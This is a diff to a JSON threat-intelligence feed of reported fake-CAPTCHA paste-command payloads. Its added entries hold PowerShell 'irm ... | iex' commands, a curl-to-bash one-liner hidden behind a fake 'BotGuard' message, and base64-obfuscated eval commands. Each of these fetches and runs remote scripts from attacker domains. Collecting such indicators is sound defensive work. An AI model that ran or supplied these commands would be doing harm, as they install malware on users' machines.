@@ -471,10 +471,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 42,
-    "ReportCount": 42,
+    "DistinctPayloadCount": 51,
+    "ReportCount": 51,
     "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
-    "LastSeen": "2026-12-14T13:34:36.421000+00:00",
+    "LastSeen": "2026-12-14T13:58:26.797000+00:00",
     "ReportIds": [
       "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
@@ -517,7 +517,16 @@
       "cmxnb7wed0o7x0omldprb33pg",
       "cmxnba3sh0ob60omltlbr4uiw",
       "cmxnbbkcv0ohg0omlxh6xwi0n",
-      "cmxnbdyrd0opa0omluu50vwsm"
+      "cmxnbdyrd0opa0omluu50vwsm",
+      "cmxnbfxup0oqw0oml5snvwlcw",
+      "cmxnbm3650ovf0omlrnvcsk6k",
+      "cmxnbxryu0pen0omlzqqp61a1",
+      "cmxnbzcoy0pip0oml6oz16cep",
+      "cmxnc11jc0pmd0omlb2mlrjfn",
+      "cmxnc26ip0pn30oml0uqhrnzy",
+      "cmxnc3ig30po80omlcr3e9q01",
+      "cmxnc592d0pty0oml2l53u66q",
+      "cmxnc8mj50pxq0oml9ibicots"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -528,11 +537,20 @@
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
       "irm 'browser.older-codes.beer/12d7d32756f229d6'|iex;",
       "irm 'browser.older-codes.beer/156d4e1d311f10d9'|iex;",
+      "irm 'browser.older-codes.beer/20bac1bef176e26c'|iex;",
+      "irm 'browser.older-codes.beer/5ae09926d4101a2d'|iex;",
+      "irm 'browser.older-codes.beer/5b00f1f37a8f11a4'|iex;",
       "irm 'browser.older-codes.beer/6c49a7ea135ee18b'|iex;",
+      "irm 'browser.older-codes.beer/6c4d341defc52f2a'|iex;",
+      "irm 'browser.older-codes.beer/7635956e7994cf23'|iex;",
+      "irm 'browser.older-codes.beer/86db0d480f04baa3'|iex;",
       "irm 'browser.older-codes.beer/9f7b128435da6fad'|iex;",
+      "irm 'browser.older-codes.beer/a25ac02a05da6597'|iex;",
       "irm 'browser.older-codes.beer/a94404dec7bc940d'|iex;",
       "irm 'browser.older-codes.beer/c55f8466c626aec8'|iex;",
       "irm 'browser.older-codes.beer/c8034f914f90c62d'|iex;",
+      "irm 'browser.older-codes.beer/cdcbc801bb218df0'|iex;",
+      "irm 'browser.older-codes.beer/d94d78510149ca7d'|iex;",
       "irm 'browser.older-codes.beer/fb01f189f8fc668d'|iex;",
       "irm 'cloflare-codes.beer/004892a6fb86ea72'|iex;",
       "irm 'cloflare-codes.beer/2907132a4c3911dc'|iex;",
@@ -731,9 +749,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 5,
-    "ReportCount": 62,
+    "ReportCount": 66,
     "FirstSeen": "2026-12-07T15:08:25.151000+00:00",
-    "LastSeen": "2026-12-14T13:33:35.065000+00:00",
+    "LastSeen": "2026-12-14T13:56:20.998000+00:00",
     "ReportIds": [
       "cmxdenn9z000h0omlqqwybw3a",
       "cmxdepkj8003l0omly20noegb",
@@ -796,7 +814,11 @@
       "cmxnaw39t0nsw0oml6igr03a8",
       "cmxnbbhps0ogd0omlqbf5jny9",
       "cmxnbcf4e0okt0oml2npmhx39",
-      "cmxnbcnfd0olz0oml76rngvr2"
+      "cmxnbcnfd0olz0oml76rngvr2",
+      "cmxnbpwdw0p4u0omle2960o10",
+      "cmxnbqtxj0p6o0omlq9eykmo4",
+      "cmxnbu6sh0p830omlj890bvwh",
+      "cmxnc5xeh0pux0omlc6p3sp1r"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/ImmOdest-56ZF6F/b53d418e-edd8-4ba0-8323-66c09d3634fe/-/raw/main/701-c6116c93b4f3 | IEX",
@@ -1032,6 +1054,19 @@
     ]
   },
   {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'n6xuj0to.mediathailandeducation.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-14T13:50:19.703000+00:00",
+    "LastSeen": "2026-12-14T13:50:19.703000+00:00",
+    "ReportIds": [
+      "cmxnby6mx0pfk0omlv967q6w6"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'n6xuj0to[.]mediathailandeducation[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
     "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'nggyt5kp.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -1237,6 +1272,19 @@
     ],
     "PayloadExamples": [
       "_ba86=52ed46;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8wMGNjMWY3ZmVkODM4ZmI2MTVmMDBjZTdmZWUyNGIyOTg4MDg2NTlhNTYxNWI1ZjJmOWZhMWQzYmU3ZmQ0N2Y5Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
+    ]
+  },
+  {
+    "Pattern": "_bd37=fa3f5a8fcc;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzcwMDQxZjI5NTA0MGNiMzk3MzU4YjAyMTBiZGYyN2M2MGI0NzYxODkyN2NmZjcyMjZkZTU1NjkxOTZkYTVhNTYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-14T13:40:27.734000+00:00",
+    "LastSeen": "2026-12-14T13:40:27.734000+00:00",
+    "ReportIds": [
+      "cmxnblhvj0osw0omlndcvu815"
+    ],
+    "PayloadExamples": [
+      "_bd37=fa3f5a8fcc;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzcwMDQxZjI5NTA0MGNiMzk3MzU4YjAyMTBiZGYyN2M2MGI0NzYxODkyN2NmZjcyMjZkZTU1NjkxOTZkYTVhNTYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\""
     ]
   },
   {
